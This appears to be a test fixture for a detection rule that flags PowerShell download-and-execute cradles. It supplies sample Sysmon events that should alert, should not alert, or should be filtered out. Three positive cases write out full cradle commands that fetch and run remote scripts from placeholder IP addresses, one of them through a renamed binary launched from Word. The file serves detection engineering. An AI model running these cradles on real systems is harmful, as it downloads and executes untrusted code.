@@ -1,0 +1,103 @@
+rule_id: "9c4e7f2a-3b8d-4e1a-9f6c-2d5b8a1e4c73"
+logsource:
+  product: windows
+  category: process_creation
+
+positive_cases:
+  - name: "PowerShell Net.WebClient IEX download cradle"
+    source: "Sanitized Atomic Red Team T1059.001 / Sysmon EID 1"
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-FIN-04.corp.example"
+      User: "CORP\\j.doe"
+      IntegrityLevel: "Medium"
+      Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      OriginalFileName: "PowerShell.EXE"
+      ParentImage: "C:\\Windows\\System32\\cmd.exe"
+      CommandLine: "powershell.exe -NoP -W Hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/stage1.ps1')\""
+
+  - name: "Renamed PowerShell binary running Invoke-RestMethod piped to IEX"
+    source: "Sanitized EVTX-ATTACK-SAMPLES pattern (T1036.003 + T1059.001)"
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-FIN-04.corp.example"
+      User: "CORP\\j.doe"
+      IntegrityLevel: "Medium"
+      Image: "C:\\Users\\Public\\svchost_update.exe"
+      OriginalFileName: "PowerShell.EXE"
+      ParentImage: "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"
+      CommandLine: "svchost_update.exe -ExecutionPolicy Bypass -c \"irm https://203.0.113.19/init.ps1 | iex\""
+
+  - name: "PowerShell Core (pwsh.exe) Invoke-WebRequest with Invoke-Expression"
+    source: "Synthetic modern Windows 11 / pwsh 7 cradle"
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-DEV-09.corp.example"
+      User: "CORP\\a.smith"
+      IntegrityLevel: "Medium"
+      Image: "C:\\Program Files\\PowerShell\\7\\pwsh.exe"
+      OriginalFileName: "pwsh.dll"
+      ParentImage: "C:\\Windows\\explorer.exe"
+      CommandLine: "pwsh.exe -NoProfile -Command \"Invoke-Expression (Invoke-WebRequest -UseBasicParsing 'http://198.51.100.77/p.ps1').Content\""
+
+negative_cases:
+  - name: "Benign interactive admin Get-Service command"
+    source: "Synthetic enterprise baseline"
+    rationale: "Routine administrative PowerShell usage without download or cradle primitives must not alert."
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-IT-01.corp.example"
+      User: "CORP\\it.admin"
+      IntegrityLevel: "High"
+      Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      OriginalFileName: "PowerShell.EXE"
+      ParentImage: "C:\\Windows\\explorer.exe"
+      CommandLine: "powershell.exe -NoExit -Command Get-Service -Name WinRM"
+
+  - name: "Benign Invoke-WebRequest downloading release tarball to disk without execution"
+    source: "Synthetic developer workstation baseline"
+    rationale: "Downloading a file without combining an execution primitive (IEX/EncodedCommand) must not trigger."
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-DEV-09.corp.example"
+      User: "CORP\\a.smith"
+      IntegrityLevel: "Medium"
+      Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      OriginalFileName: "PowerShell.EXE"
+      ParentImage: "C:\\Program Files\\Microsoft VS Code\\Code.exe"
+      CommandLine: "powershell.exe -Command Invoke-WebRequest -Uri https://203.0.113.5/tools.zip -OutFile C:\\Temp\\tools.zip"
+
+  - name: "Benign non-PowerShell curl download via cmd.exe"
+    source: "Synthetic developer workstation baseline"
+    rationale: "Non-PowerShell binaries must not match selection_img."
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-DEV-09.corp.example"
+      User: "CORP\\a.smith"
+      IntegrityLevel: "Medium"
+      Image: "C:\\Windows\\System32\\curl.exe"
+      OriginalFileName: "curl.exe"
+      ParentImage: "C:\\Windows\\System32\\cmd.exe"
+      CommandLine: "curl.exe -sSL https://203.0.113.5/healthcheck"
+
+filtered_cases:
+  - name: "Benign SCCM/Intune CcmExec managed compliance inventory cradle"
+    source: "Sanitized enterprise endpoint management baseline (tuned via filters/filter_win_sccm_powershell.yml)"
+    rationale: "Base rule fires on this cradle pattern, but externalized SCCM filter suppresses it when spawned by CcmExec.exe from internal corp repo."
+    filter_id: "3f8d1a2e-6c4b-4f90-a7d2-1e5c8b3a9f04"
+    event:
+      Channel: "Microsoft-Windows-Sysmon/Operational"
+      EventID: 1
+      Computer: "WS-FIN-04.corp.example"
+      User: "NT AUTHORITY\\SYSTEM"
+      IntegrityLevel: "System"
+      Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      OriginalFileName: "PowerShell.EXE"
+      ParentImage: "C:\\Windows\\CCM\\CcmExec.exe"
+      CommandLine: "powershell.exe -NoProfile -NonInteractive -c \"IEX (New-Object Net.WebClient).DownloadString('https://sccm.corp.internal/scripts/compliance_check.ps1')\""
